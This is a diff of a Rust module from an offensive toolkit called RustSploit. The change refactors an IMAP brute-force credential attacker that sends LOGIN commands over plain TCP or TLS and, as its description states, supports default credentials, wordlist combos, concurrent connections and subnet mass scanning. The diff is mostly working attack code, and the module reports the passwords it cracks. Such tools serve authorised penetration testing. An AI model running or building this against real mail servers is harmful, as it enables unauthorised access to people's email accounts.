@@ -1,23 +1,18 @@
-use anyhow::{Context, Result, anyhow};
-use colored::*;
+//! IMAP credential probe — blocking LOGIN exchange over plain TCP or
+//! implicit TLS, deduplicated into a single generic-over-stream routine.
+//! Harness concerns (wordlists, streaming, retries, loot) live in
+//! `creds_helper` + the engine.
+
+use anyhow::Result;
 use native_tls::TlsConnector;
-use std::io::Write;
-use std::net::IpAddr;
+use std::io::{Read, Write};
+use std::net::ToSocketAddrs;
 use std::time::Duration;
 
-use crate::module::{Finding, FindingKind, ModuleCtx, ModuleOutcome};
-use crate::utils::{
-    BruteforceConfig, LoginResult, SubnetScanConfig, generate_combos_mode, is_subnet_target,
-    load_credential_file, parse_combo_mode, run_bruteforce, run_subnet_bruteforce,
-};
-use crate::utils::{
-    cfg_prompt_default, cfg_prompt_existing_file, cfg_prompt_int_range, cfg_prompt_output_file,
-    cfg_prompt_yes_no, get_filename_in_current_dir, load_lines,
-};
-
-// ============================================================================
-// Constants
-// ============================================================================
+use crate::module::{ModuleCtx, ModuleOutcome};
+use crate::utils::LoginResult;
+use crate::utils::cfg_prompt_yes_no;
+use crate::utils::creds_helper::{self, CredsRun};
 
 const DEFAULT_IMAP_PORT: u16 = 143;
 const DEFAULT_IMAPS_PORT: u16 = 993;
@@ -41,10 +36,7 @@ const DEFAULT_CREDENTIALS: &[(&str, &str)] = &[
 pub fn info() -> crate::module_info::ModuleInfo {
     crate::module_info::ModuleInfo {
         name: "IMAP Brute Force".to_string(),
-        description: "Brute-force IMAP authentication using raw TCP protocol with TLS/IMAPS \
-            support. Sends IMAP LOGIN commands, handles greeting banners, and supports \
-            default credential testing, combo mode, concurrent connections, and subnet/mass \
-            scanning."
+        description: "Brute-force IMAP authentication using raw TCP protocol with TLS/IMAPS support. Sends IMAP LOGIN commands, handles greeting banners, and supports default credential testing, combo mode, concurrent connections, and subnet/mass scanning."
             .to_string(),
         authors: vec!["RustSploit Contributors".to_string()],
         references: vec!["https://datatracker.ietf.org/doc/html/rfc3501".to_string()],
@@ -54,25 +46,70 @@ pub fn info() -> crate::module_info::ModuleInfo {
     }
 }
 
-// ============================================================================
-// Error Classification
-// ============================================================================
-
-#[derive(Debug, Clone, PartialEq)]
-enum ImapErrorType {
-    AuthenticationFailed,
-    ConnectionRefused,
-    ConnectionTimeout,
-    TlsError,
-    ProtocolError,
-    Unknown,
+/// One failed probe attempt: the wire message plus whether the engine
+/// should retry it (transient transport faults) or record it as-is
+/// (deterministic protocol/TLS rejections). Replaces the old
+/// classify-by-substring error enum — the attempt knows which case it is
+/// in at each site, so no message-string guessing is needed.
+struct ProbeFailure {
+    message: String,
+    retryable: bool,
 }
 
-/// Read from `stream` until a CRLF is seen (or the buffer fills / the socket
-/// times out), returning the number of bytes written into `buf`. TCP does not
-/// preserve message boundaries, so a single `read()` can return a partial IMAP
-/// reply — looping is what makes the banner/response checks reliable.
-fn read_imap_reply(stream: &mut dyn std::io::Read, buf: &mut [u8]) -> std::io::Result<usize> {
+fn fail(message: impl Into<String>, retryable: bool) -> ProbeFailure {
+    ProbeFailure {
+        message: message.into(),
+        retryable,
+    }
+}
+
+pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
+    let use_tls = cfg_prompt_yes_no("use_tls", "Use TLS/IMAPS?", false).await?;
+    let default_port = if use_tls {
+        DEFAULT_IMAPS_PORT
+    } else {
+        DEFAULT_IMAP_PORT
+    };
+
+    creds_helper::run(
+        ctx,
+        CredsRun {
+            service_name: "imap",
+            default_port,
+            source_module: "creds/generic/imap_bruteforce",
+            defaults: DEFAULT_CREDENTIALS,
+            password_only: false,
+            skip_precheck: false,
+        },
+        move |host, port, user, pass, timeout| async move {
+            // The probe is blocking std IO; run it off the async runtime.
+            // The helper's outer timeout still bounds the attempt (the
+            // blocking thread ends at its own socket deadline).
+            let joined = tokio::task::spawn_blocking(move || {
+                attempt_imap_login(&host, port, &user, &pass, use_tls, timeout)
+            })
+            .await;
+            match joined {
+                Ok(Ok(true)) => LoginResult::Success,
+                Ok(Ok(false)) => LoginResult::AuthFailed,
+                Ok(Err(f)) => LoginResult::Error {
+                    message: f.message,
+                    retryable: f.retryable,
+                },
+                Err(e) => LoginResult::Error {
+                    message: format!("task panic: {e}"),
+                    retryable: false,
+                },
+            }
+        },
+    )
+    .await
+}
+
+/// Read one IMAP reply: loop until a CRLF-terminated chunk arrives (a
+/// greeting split across TCP segments must not be misread), bounded by the
+/// buffer (and the socket timeouts set by the caller).
+fn read_imap_reply(stream: &mut dyn Read, buf: &mut [u8]) -> std::io::Result<usize> {
     let mut total = 0usize;
     while total < buf.len() {
         let n = stream.read(&mut buf[total..])?;
@@ -80,681 +117,141 @@ fn read_imap_reply(stream: &mut dyn std::io::Read, buf: &mut [u8]) -> std::io::R
             break;
         }
         total += n;
-        if buf[..total].windows(2).any(|w| w == b"\r\n") || buf[..total].ends_with(b"\n") {
+        let filled: &[u8] = match buf.get(..total) {
+            Some(b) => b,
+            None => &[],
+        };
+        if filled.windows(2).any(|w| w == b"\r\n") || filled.ends_with(b"\n") {
             break;
         }
     }
     Ok(total)
 }
 
-impl ImapErrorType {
-    fn classify_error(msg: &str) -> Self {
-        let lower = msg.to_lowercase();
-        if lower.contains("authentication")
-            || lower.contains("login")
-            || lower.contains("invalid credential")
-            || lower.contains("a001 no")
-        {
-            Self::AuthenticationFailed
-        } else if lower.contains("refused")
-            || lower.contains("reset")
-            || lower.contains("broken pipe")
-        {
-            Self::ConnectionRefused
-        } else if lower.contains("timeout")
-            || lower.contains("timed out")
-            || lower.contains("deadline")
-        {
-            Self::ConnectionTimeout
-        } else if lower.contains("tls")
-            || lower.contains("ssl")
-            || lower.contains("certificate")
-            || lower.contains("handshake")
-        {
-            Self::TlsError
-        } else if lower.contains("protocol")
-            || lower.contains("unexpected")
-            || lower.contains("banner")
-        {
-            Self::ProtocolError
-        } else {
-            Self::Unknown
-        }
-    }
-
-    fn is_retryable(&self) -> bool {
-        matches!(
-            self,
-            Self::ConnectionRefused | Self::ConnectionTimeout | Self::Unknown
-        )
-    }
-
-    fn description(&self) -> &'static str {
-        match self {
-            Self::AuthenticationFailed => "Authentication failed",
-            Self::ConnectionRefused => "Connection refused/reset",
-            Self::ConnectionTimeout => "Connection timed out",
-            Self::TlsError => "TLS/SSL error",
-            Self::ProtocolError => "Protocol error",
-            Self::Unknown => "Unknown error",
-        }
-    }
-}
-
-#[derive(Debug)]
-struct ImapError {
-    error_type: ImapErrorType,
-    message: String,
-}
-
-impl std::fmt::Display for ImapError {
-    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
-        write!(f, "[{}] {}", self.error_type.description(), self.message)
-    }
-}
-
-impl std::error::Error for ImapError {}
-
-impl ImapError {
-    fn from_anyhow(err: anyhow::Error) -> Self {
-        let msg = err.to_string();
-        let error_type = ImapErrorType::classify_error(&msg);
-        Self {
-            error_type,
-            message: msg,
-        }
-    }
-}
-
-// ============================================================================
-// Module Entry Point
-// ============================================================================
-
-pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
-    let target = ctx
-        .target
-        .as_single()
-        .context("imap_bruteforce requires a single-host target")?;
-    crate::mprintln!(
-        "\n{}",
-        "=== IMAP Bruteforce Module (RustSploit) ===".bold().cyan()
-    );
-    crate::mprintln!();
-
-    // --- Subnet Scan Mode ---
-    if is_subnet_target(target) {
-        crate::mprintln!("{}", format!("[*] Target: {} (Subnet Scan)", target).cyan());
-
-        let use_tls = cfg_prompt_yes_no("use_tls", "Use TLS/IMAPS?", false).await?;
-        let default_port = if use_tls {
-            DEFAULT_IMAPS_PORT
-        } else {
-            DEFAULT_IMAP_PORT
-        };
-        let port =
-            cfg_prompt_int_range("port", "Port", default_port as i64, 1, 65535).await? as u16;
-        let usernames_file =
-            cfg_prompt_existing_file("username_wordlist", "Username wordlist").await?;
-        let passwords_file =
-            cfg_prompt_existing_file("password_wordlist", "Password wordlist").await?;
-        let users = load_lines(&usernames_file)?;
-        let passes = load_lines(&passwords_file)?;
-        if users.is_empty() {
-            return Err(anyhow!("User list empty"));
-        }
-        if passes.is_empty() {
-            return Err(anyhow!("Pass list empty"));
-        }
-
-        let concurrency = cfg_prompt_int_range("concurrency", "Max concurrent hosts", 50, 1, 10000)
-            .await? as usize;
-        let verbose = cfg_prompt_yes_no("verbose", "Verbose mode?", false).await?;
-        let output_file = cfg_prompt_output_file(
-            "output_file",
-            "Output result file",
-            "imap_subnet_results.txt",
-        )
-        .await?;
-
-        let connection_timeout: u64 = 5;
-
-        let limiter = ctx.limiter.clone();
-        let module_path = ctx.module_path.clone();
-        let hits = run_subnet_bruteforce(
-            target,
-            port,
-            users,
-            passes,
-            &SubnetScanConfig {
-                concurrency,
-                verbose,
-                output_file,
-                service_name: "imap",
-                jitter_ms: 50,
-                source_module: "creds/generic/imap_bruteforce",
-                skip_tcp_check: false,
-                state_file: None,
-            },
-            move |ip: IpAddr, port: u16, user: String, pass: String| {
-                let limiter = limiter.clone();
-                let module_path = module_path.clone();
-                async move {
-                    let target_str = ip.to_string();
-                    limiter.acquire(&module_path, &target_str).await;
-                    let res = tokio::task::spawn_blocking(move || {
-                        attempt_imap_login(
-                            &target_str,
-                            port,
-                            &user,
-                            &pass,
-                            use_tls,
-                            connection_timeout,
-                        )
-                    })
-                    .await;
-                    match res {
-                        Ok(Ok(true)) => LoginResult::Success,
-                        Ok(Ok(false)) => LoginResult::AuthFailed,
-                        Ok(Err(e)) => {
-                            // Retry back-off is the engine's job (it applies an
-                            // exponential+jitter delay before its own retries);
-                            // a constant 500ms sleep here only duplicated it.
-                            let retryable = e.error_type.is_retryable();
-                            LoginResult::Error {
-                                message: e.message,
-                                retryable,
-                            }
-                        }
-                        Err(e) => LoginResult::Error {
-                            message: format!("Task panic: {}", e),
-                            retryable: false,
-                        },
-                    }
-                }
-            },
-        )
-        .await?;
-        let mut outcome = ModuleOutcome::ok();
-        for (host, user, pass) in &hits {
-            outcome.findings.push(Finding {
-                target: host.clone(),
-                kind: FindingKind::Credential,
-                message: format!("Valid IMAP credentials found: {}:{}", user, pass),
-                data: Some(serde_json::json!({
-                    "username": user,
-                    "password": pass,
-                    "service": "imap",
-                    "port": port,
-                })),
-            });
-        }
-        return Ok(outcome);
-    }
-
-    // --- Single Target Mode ---
-    let mut outcome = ModuleOutcome::ok();
-    let use_tls = cfg_prompt_yes_no("use_tls", "Use TLS/IMAPS?", false).await?;
-    let default_port = if use_tls {
-        DEFAULT_IMAPS_PORT
-    } else {
-        DEFAULT_IMAP_PORT
-    };
-    let port = cfg_prompt_int_range("port", "Port", default_port as i64, 1, 65535).await? as u16;
-
-    let use_defaults =
-        cfg_prompt_yes_no("use_defaults", "Try default credentials first?", true).await?;
-
-    let usernames_file =
-        if cfg_prompt_yes_no("use_username_wordlist", "Use username wordlist?", true).await? {
-            Some(cfg_prompt_existing_file("username_wordlist", "Username wordlist").await?)
-        } else {
-            None
-        };
-
-    let passwords_file =
-        if cfg_prompt_yes_no("use_password_wordlist", "Use password wordlist?", true).await? {
-            Some(cfg_prompt_existing_file("password_wordlist", "Password wordlist").await?)
-        } else {
-            None
-        };
-
-    if !use_defaults && usernames_file.is_none() && passwords_file.is_none() {
-        return Err(anyhow!(
-            "At least one wordlist or default credentials must be enabled"
-        ));
-    }
-
-    let concurrency =
-        cfg_prompt_int_range("concurrency", "Max concurrent tasks", 10, 1, 256).await? as usize;
-    let connection_timeout =
-        cfg_prompt_int_range("timeout", "Connection timeout (seconds)", 5, 1, 60).await? as u64;
-    let retry_on_error =
-        cfg_prompt_yes_no("retry_on_error", "Retry on connection errors?", true).await?;
-    let max_retries = if retry_on_error {
-        cfg_prompt_int_range("max_retries", "Max retries per attempt", 2, 1, 10).await? as usize
-    } else {
-        0
-    };
-    let stop_on_success =
-        cfg_prompt_yes_no("stop_on_success", "Stop on first success?", true).await?;
-    let save_results = cfg_prompt_yes_no("save_results", "Save results to file?", true).await?;
-    let save_path = if save_results {
-        Some(cfg_prompt_output_file("output_file", "Output file", "imap_brute_results.txt").await?)
-    } else {
-        None
-    };
-    let verbose = cfg_prompt_yes_no("verbose", "Verbose mode?", false).await?;
-    let combo_input =
-        cfg_prompt_default("combo_mode", "Combo mode (linear/combo/spray)", "combo").await?;
-
-    crate::mprintln!(
-        "\n{}",
-        format!("[*] Starting brute-force on {}:{}", target, port).cyan()
-    );
-
-    // Load wordlists
-    let mut usernames = Vec::new();
-    if let Some(ref file) = usernames_file {
-        usernames = load_lines(file)?;
-        if usernames.is_empty() {
-            crate::mprintln!("{}", "[!] Username wordlist is empty.".yellow());
-        } else {
-            crate::mprintln!(
-                "{}",
-                format!("[*] Loaded {} usernames", usernames.len()).green()
-            );
-        }
-    }
-
-    let mut passwords = Vec::new();
-    if let Some(ref file) = passwords_file {
-        passwords = load_lines(file)?;
-        if passwords.is_empty() {
-            crate::mprintln!("{}", "[!] Password wordlist is empty.".yellow());
-        } else {
-            crate::mprintln!(
-                "{}",
-                format!("[*] Loaded {} passwords", passwords.len()).green()
-            );
-        }
-    }
-
-    // Add default credentials if requested
-    if use_defaults {
-        for (user, pass) in DEFAULT_CREDENTIALS {
-            if !usernames.contains(&user.to_string()) {
-                usernames.push(user.to_string());
-            }
-            if !passwords.contains(&pass.to_string()) {
-                passwords.push(pass.to_string());
-            }
-        }
-        crate::mprintln!(
-            "{}",
-            format!(
-                "[*] Added {} default credentials",
-                DEFAULT_CREDENTIALS.len()
-            )
-            .green()
-        );
-    }
-
-    if usernames.is_empty() {
-        return Err(anyhow!("No usernames available"));
-    }
-    if passwords.is_empty() {
-        return Err(anyhow!("No passwords available"));
-    }
-
-    let mut combos = generate_combos_mode(&usernames, &passwords, parse_combo_mode(&combo_input));
-    if cfg_prompt_yes_no(
-        "cred_file",
-        "Load additional user:pass combos from file?",
-        false,
-    )
-    .await?
-    {
-        let cred_path =
-            cfg_prompt_existing_file("cred_file_path", "Credential file (user:pass per line)")
-                .await?;
-        combos.extend(load_credential_file(&cred_path)?);
-    }
-
-    let limiter = ctx.limiter.clone();
-    let module_path = ctx.module_path.clone();
-    let try_login = move |t: String, p: u16, user: String, pass: String| {
-        let limiter = limiter.clone();
-        let module_path = module_path.clone();
-        async move {
-            limiter.acquire(&module_path, &t).await;
-            let res = tokio::task::spawn_blocking(move || {
-                attempt_imap_login(&t, p, &user, &pass, use_tls, connection_timeout)
-            })
-            .await;
-            match res {
-                Ok(Ok(true)) => LoginResult::Success,
-                Ok(Ok(false)) => LoginResult::AuthFailed,
-                Ok(Err(e)) => {
-                    // Retry back-off is the engine's job (exponential + jitter);
-                    // a constant 500ms sleep here only duplicated it.
-                    let retryable = e.error_type.is_retryable();
-                    LoginResult::Error {
-                        message: e.message,
-                        retryable,
-                    }
-                }
-                Err(e) => LoginResult::Error {
-                    message: format!("Task panic: {}", e),
-                    retryable: false,
-                },
-            }
-        }
-    };
-
-    let result = run_bruteforce(
-        &BruteforceConfig {
-            target: target.to_string(),
-            port,
-            concurrency,
-            stop_on_success,
-            verbose,
-            delay_ms: 0,
-            max_retries,
-            service_name: "imap",
-            jitter_ms: 50,
-            source_module: "creds/generic/imap_bruteforce",
-        },
-        combos,
-        try_login,
-    )
-    .await?;
-
-    result.print_found();
-    if let Some(ref path) = save_path {
-        result.save_to_file(path)?;
-    }
-
-    // Unknown / errored attempts
-    if !result.errors.is_empty() {
-        crate::mprintln!(
-            "{}",
-            format!(
-                "[?] Collected {} unknown/errored IMAP responses.",
-                result.errors.len()
-            )
-            .yellow()
-            .bold()
-        );
-        if cfg_prompt_yes_no(
-            "save_unknown_responses",
-            "Save unknown responses to file?",
-            true,
-        )
-        .await?
-        {
-            let default_name = "imap_unknown_responses.txt";
-            let fname = cfg_prompt_output_file(
-                "unknown_responses_file",
-                "What should the unknown results be saved as?",
-                default_name,
-            )
-            .await?;
-            let filename = get_filename_in_current_dir(&fname);
-            use std::os::unix::fs::OpenOptionsExt;
-            let mut opts = std::fs::OpenOptions::new();
-            opts.write(true).create(true).truncate(true);
-            opts.mode(0o600);
-            match opts.open(&filename) {
-                Ok(mut file) => {
-                    writeln!(
-                        file,
-                        "# IMAP Bruteforce Unknown/Errored Responses (host,user,pass,error)"
-                    )?;
-                    for (host, user, pass, msg) in &result.errors {
-                        writeln!(file, "{} -> {}:{} - {}", host, user, pass, msg)?;
-                    }
-                    file.flush()?;
-                    crate::mprintln!(
-                        "{}",
-                        format!("[+] Unknown responses saved to '{}'", filename.display()).green()
-                    );
-                }
-                Err(e) => {
-                    crate::mprintln!(
-                        "{}",
-                        format!(
-                            "[!] Could not create unknown response file '{}': {}",
-                            filename.display(),
-                            e
-                        )
-                        .red()
-                    );
-                }
-            }
-        }
-    }
-
-    for (host, user, pass) in &result.found {
-        outcome.findings.push(Finding {
-            target: host.clone(),
-            kind: FindingKind::Credential,
-            message: format!("Valid IMAP credentials found: {}:{}", user, pass),
-            data: Some(serde_json::json!({
-                "username": user,
-                "password": pass,
-                "service": "imap",
-                "port": port,
-            })),
-        });
-    }
-    Ok(outcome)
-}
-
-// ============================================================================
-// IMAP Protocol Functions
-// ============================================================================
-
-/// Attempt IMAP LOGIN authentication.
-/// Connects, reads the greeting banner (* OK ...), sends LOGIN command,
-/// and checks for A001 OK (success) or A001 NO (failure).
-/// Returns Ok(true) on success, Ok(false) on auth rejection, Err on connection issues.
 fn attempt_imap_login(
     target: &str,
     port: u16,
     user: &str,
     pass: &str,
     use_tls: bool,
-    timeout_secs: u64,
-) -> std::result::Result<bool, ImapError> {
+    timeout: Duration,
+) -> std::result::Result<bool, ProbeFailure> {
     let addr = crate::utils::network::format_host_port(target, port);
-    let timeout = Duration::from_secs(timeout_secs);
 
     // CRLF injection guard: even inside a quoted IMAP string, CR/LF breaks
     // out of the LOGIN line and injects a new command.
     if user.contains(['\r', '\n']) || pass.contains(['\r', '\n']) {
-        return Err(ImapError {
-            error_type: ImapErrorType::ProtocolError,
-            message: "credential contains CR/LF — rejected (protocol injection guard)".to_string(),
-        });
+        return Err(fail(
+            "credential contains CR/LF — rejected (protocol injection guard)",
+            false,
+        ));
     }
     // IMAP LOGIN command: escape backslashes and quotes per RFC 3501 Section 9
     let escaped_user = user.replace('\\', "\\\\").replace('"', "\\\"");
     let escaped_pass = pass.replace('\\', "\\\\").replace('"', "\\\"");
     let login_cmd = format!("A001 LOGIN \"{}\" \"{}\"\r\n", escaped_user, escaped_pass);
 
+    let socket_addr = addr
+        .to_socket_addrs()
+        .map_err(|e| fail(format!("resolve {addr}: {e}"), true))?
+        .next()
+        .ok_or_else(|| fail("Resolution failed", true))?;
+
+    let stream = crate::utils::blocking_tcp_connect(&socket_addr, timeout)
+        .map_err(|e| fail(format!("connect: {e}"), true))?;
+    if let Err(e) = stream.set_nodelay(true) {
+        crate::meprintln!("[!] Socket option error: {}", e);
+    }
+    stream
+        .set_read_timeout(Some(timeout))
+        .map_err(|e| fail(format!("set read timeout: {e}"), false))?;
+    stream
+        .set_write_timeout(Some(timeout))
+        .map_err(|e| fail(format!("set write timeout: {e}"), false))?;
+
     if use_tls {
         let connector = TlsConnector::builder()
             .danger_accept_invalid_certs(!crate::utils::network::get_global_strict_tls())
             .build()
-            .map_err(|e| ImapError {
-                error_type: ImapErrorType::TlsError,
-                message: e.to_string(),
-            })?;
-
-        let socket_addr = std::net::ToSocketAddrs::to_socket_addrs(&addr)
-            .map_err(|e| ImapError::from_anyhow(e.into()))?
-            .next()
-            .ok_or_else(|| ImapError {
-                error_type: ImapErrorType::ConnectionRefused,
-                message: "Resolution failed".to_string(),
-            })?;
-
-        let stream = crate::utils::blocking_tcp_connect(&socket_addr, timeout)
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-        if let Err(e) = stream.set_nodelay(true) {
-            crate::meprintln!("[!] Socket option error: {}", e);
-        }
-        stream
-            .set_read_timeout(Some(timeout))
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-        stream
-            .set_write_timeout(Some(timeout))
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-
-        let mut stream = connector.connect(target, stream).map_err(|e| ImapError {
-            error_type: ImapErrorType::TlsError,
-            message: e.to_string(),
-        })?;
-
-        // Read IMAP greeting banner — loop to a full CRLF so a greeting split
-        // across TCP segments is not misread as a protocol error.
-        let mut buffer = [0u8; 2048];
-        let n = read_imap_reply(&mut stream, &mut buffer)
-            .map_err(|e| ImapError::from_anyhow(anyhow::anyhow!("IMAP banner: {e}")))?;
-        if n == 0 {
-            return Err(ImapError {
-                error_type: ImapErrorType::ConnectionRefused,
-                message: "server closed the connection before the greeting".to_string(),
-            });
-        }
-        let banner = String::from_utf8_lossy(&buffer[..n]);
-        if !banner.contains("* OK") && !banner.contains("* PREAUTH") {
-            return Err(ImapError {
-                error_type: ImapErrorType::ProtocolError,
-                message: format!("Unexpected IMAP banner: {}", banner.trim()),
-            });
-        }
-
-        // Send LOGIN command
-        stream
-            .write_all(login_cmd.as_bytes())
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-
-        let n = read_imap_reply(&mut stream, &mut buffer)
-            .map_err(|e| ImapError::from_anyhow(anyhow::anyhow!("IMAP LOGIN response: {e}")))?;
-        if n == 0 {
-            return Err(ImapError {
-                error_type: ImapErrorType::ConnectionRefused,
-                message: "server closed the connection during LOGIN".to_string(),
-            });
-        }
-        let response = String::from_utf8_lossy(&buffer[..n]);
-
-        if response.contains("A001 OK") {
-            // Clean logout
-            if let Err(e) = stream.write_all(b"A002 LOGOUT\r\n") {
-                crate::meprintln!("[!] IMAP LOGOUT write error: {}", e);
-            }
-            return Ok(true);
-        }
-        // `A001 NO` is the definitive rejection. `A001 BAD` (RFC 3501 §7.1.3)
-        // means the COMMAND was malformed/refused — not that the password was
-        // wrong — so report it as a protocol error instead of a verdict.
-        if response.contains("A001 NO") {
-            return Ok(false);
-        }
-        if response.contains("A001 BAD") {
-            return Err(ImapError {
-                error_type: ImapErrorType::ProtocolError,
-                message: format!("server rejected the LOGIN command: {}", response.trim()),
-            });
-        }
-
-        Err(ImapError {
-            error_type: ImapErrorType::ProtocolError,
-            message: format!("Unexpected LOGIN response: {}", response.trim()),
-        })
+            .map_err(|e| fail(format!("TLS connector: {e}"), false))?;
+        let mut tls_stream = connector
+            .connect(target, stream)
+            .map_err(|e| fail(format!("TLS handshake: {e}"), false))?;
+        imap_login_over(&mut tls_stream, &login_cmd)
     } else {
-        // Plaintext IMAP connection
-        let socket_addr = std::net::ToSocketAddrs::to_socket_addrs(&addr)
-            .map_err(|e| ImapError::from_anyhow(e.into()))?
-            .next()
-            .ok_or_else(|| ImapError {
-                error_type: ImapErrorType::ConnectionRefused,
-                message: "Resolution failed".to_string(),
-            })?;
-
-        let mut stream = crate::utils::blocking_tcp_connect(&socket_addr, timeout)
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-        if let Err(e) = stream.set_nodelay(true) {
-            crate::meprintln!("[!] Socket option error: {}", e);
-        }
-        stream
-            .set_read_timeout(Some(timeout))
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-        stream
-            .set_write_timeout(Some(timeout))
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-
-        // Read IMAP greeting banner — loop to a full CRLF so a greeting split
-        // across TCP segments is not misread as a protocol error.
-        let mut buffer = [0u8; 2048];
-        let n = read_imap_reply(&mut stream, &mut buffer)
-            .map_err(|e| ImapError::from_anyhow(anyhow::anyhow!("IMAP banner: {e}")))?;
-        if n == 0 {
-            return Err(ImapError {
-                error_type: ImapErrorType::ConnectionRefused,
-                message: "server closed the connection before the greeting".to_string(),
-            });
-        }
-        let banner = String::from_utf8_lossy(&buffer[..n]);
-        if !banner.contains("* OK") && !banner.contains("* PREAUTH") {
-            return Err(ImapError {
-                error_type: ImapErrorType::ProtocolError,
-                message: format!("Unexpected IMAP banner: {}", banner.trim()),
-            });
-        }
-
-        // Send LOGIN command
-        stream
-            .write_all(login_cmd.as_bytes())
-            .map_err(|e| ImapError::from_anyhow(e.into()))?;
-
-        let n = read_imap_reply(&mut stream, &mut buffer)
-            .map_err(|e| ImapError::from_anyhow(anyhow::anyhow!("IMAP LOGIN response: {e}")))?;
-        if n == 0 {
-            return Err(ImapError {
-                error_type: ImapErrorType::ConnectionRefused,
-                message: "server closed the connection during LOGIN".to_string(),
-            });
-        }
-        let response = String::from_utf8_lossy(&buffer[..n]);
-
-        if response.contains("A001 OK") {
-            // Clean logout
-            if let Err(e) = stream.write_all(b"A002 LOGOUT\r\n") {
-                crate::meprintln!("[!] IMAP LOGOUT write error: {}", e);
-            }
-            return Ok(true);
-        }
-        // `A001 NO` is the definitive rejection. `A001 BAD` (RFC 3501 §7.1.3)
-        // means the COMMAND was malformed/refused — not that the password was
-        // wrong — so report it as a protocol error instead of a verdict.
-        if response.contains("A001 NO") {
-            return Ok(false);
-        }
-        if response.contains("A001 BAD") {
-            return Err(ImapError {
-                error_type: ImapErrorType::ProtocolError,
-                message: format!("server rejected the LOGIN command: {}", response.trim()),
-            });
-        }
-
-        Err(ImapError {
-            error_type: ImapErrorType::ProtocolError,
-            message: format!("Unexpected LOGIN response: {}", response.trim()),
-        })
+        let mut plain_stream = stream;
+        imap_login_over(&mut plain_stream, &login_cmd)
     }
+}
+
+/// The LOGIN exchange itself, identical over plain TCP and TLS (the old
+/// code carried two ~90-line copies of it, one per transport).
+fn imap_login_over<S: Read + Write>(
+    stream: &mut S,
+    login_cmd: &str,
+) -> std::result::Result<bool, ProbeFailure> {
+    // Read IMAP greeting banner — loop to a full CRLF so a greeting split
+    // across TCP segments is not misread as a protocol error.
+    let mut buffer = [0u8; 2048];
+    let n = read_imap_reply(stream, &mut buffer)
+        .map_err(|e| fail(format!("IMAP banner: {e}"), true))?;
+    if n == 0 {
+        return Err(fail(
+            "server closed the connection before the greeting",
+            true,
+        ));
+    }
+    let banner_bytes: &[u8] = match buffer.get(..n) {
+        Some(b) => b,
+        None => return Err(fail("IMAP banner slice out of range", false)),
+    };
+    let banner = String::from_utf8_lossy(banner_bytes);
+    if !banner.contains("* OK") && !banner.contains("* PREAUTH") {
+        return Err(fail(
+            format!("Unexpected IMAP banner: {}", banner.trim()),
+            false,
+        ));
+    }
+
+    stream
+        .write_all(login_cmd.as_bytes())
+        .map_err(|e| fail(format!("IMAP LOGIN write: {e}"), true))?;
+
+    let n = read_imap_reply(stream, &mut buffer)
+        .map_err(|e| fail(format!("IMAP LOGIN response: {e}"), true))?;
+    if n == 0 {
+        return Err(fail("server closed the connection during LOGIN", true));
+    }
+    let response_bytes: &[u8] = match buffer.get(..n) {
+        Some(b) => b,
+        None => return Err(fail("IMAP LOGIN response slice out of range", false)),
+    };
+    let response = String::from_utf8_lossy(response_bytes);
+
+    if response.contains("A001 OK") {
+        // Clean logout (best-effort: the verdict is already success).
+        if let Err(e) = stream.write_all(b"A002 LOGOUT\r\n") {
+            crate::meprintln!("[!] IMAP LOGOUT write error: {}", e);
+        }
+        return Ok(true);
+    }
+    // `A001 NO` is the definitive rejection. `A001 BAD` (RFC 3501 §7.1.3)
+    // means the COMMAND was malformed/refused — not that the password was
+    // wrong — so report it as a protocol error instead of a verdict.
+    if response.contains("A001 NO") {
+        return Ok(false);
+    }
+    if response.contains("A001 BAD") {
+        return Err(fail(
+            format!("server rejected the LOGIN command: {}", response.trim()),
+            false,
+        ));
+    }
+
+    Err(fail(
+        format!("Unexpected LOGIN response: {}", response.trim()),
+        false,
+    ))
 }
 
 /// Pre-flight validation: wordlist/credential-file paths and port values
